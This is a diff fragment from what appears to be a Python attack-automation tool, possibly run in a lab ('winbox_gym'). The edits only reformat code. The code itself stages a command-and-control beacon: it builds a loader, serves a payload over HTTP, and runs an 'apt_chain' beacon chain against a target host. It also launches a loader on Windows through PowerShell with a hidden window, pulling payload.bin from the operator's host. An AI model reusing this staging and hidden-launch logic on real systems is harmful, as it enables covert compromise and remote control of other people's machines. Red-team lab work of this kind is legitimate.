@@ -524,8 +524,7 @@ WINDOWS_LOADER_KNOB: str = "loop_windows_hyperloader"
 the Windows beacon deploys (auto_pwn -> HyperLoader integration)."""
 
 _CHAIN_PREP_STEPS: str = (
-    "bind_http_port,c2_ready,beacon_build,loader_clone,"
-    "loader_build,stage_wrap,stage_bin,stage_loader,serve"
+    "bind_http_port,c2_ready,beacon_build,loader_clone,loader_build,stage_wrap,stage_bin,stage_loader,serve"
 )
 _CHAIN_PREP_DEADLINE_S: float = 1800.0
 _CHAIN_PREP_POLL_S: float = 15.0
@@ -569,10 +568,7 @@ def _run_chain_prep(host: str, sessions_dir: Path, tlog: Callable[[str], None]) 
     stage = Path("sessions") / _STAGE_NAME
     if loader.exists() and stage.exists():
         return True
-    command = (
-        f"apt_chain apt_compressloader_beacon --target {host} "
-        f"--step {_CHAIN_PREP_STEPS} --no-checkpoint"
-    )
+    command = f"apt_chain apt_compressloader_beacon --target {host} --step {_CHAIN_PREP_STEPS} --no-checkpoint"
     log_path = sessions_dir / f"chain_prep_{_sanitize_filename(host)}.log"
     worker_args = [
         sys.executable,
@@ -706,9 +702,17 @@ def _deploy_windows_beacon_winbox(
         return
     launch = winbox_gym.run_cli(
         [
-            "exec", "--timeout", "120", "powershell", "-c", "Start-Process",
-            "Z:\\loader4.exe", "-ArgumentList",
-            f"{lhost},{http_port},/s/payload.bin,2", "-WindowStyle", "Hidden",
+            "exec",
+            "--timeout",
+            "120",
+            "powershell",
+            "-c",
+            "Start-Process",
+            "Z:\\loader4.exe",
+            "-ArgumentList",
+            f"{lhost},{http_port},/s/payload.bin,2",
+            "-WindowStyle",
+            "Hidden",
         ],
         timeout=180,
     )
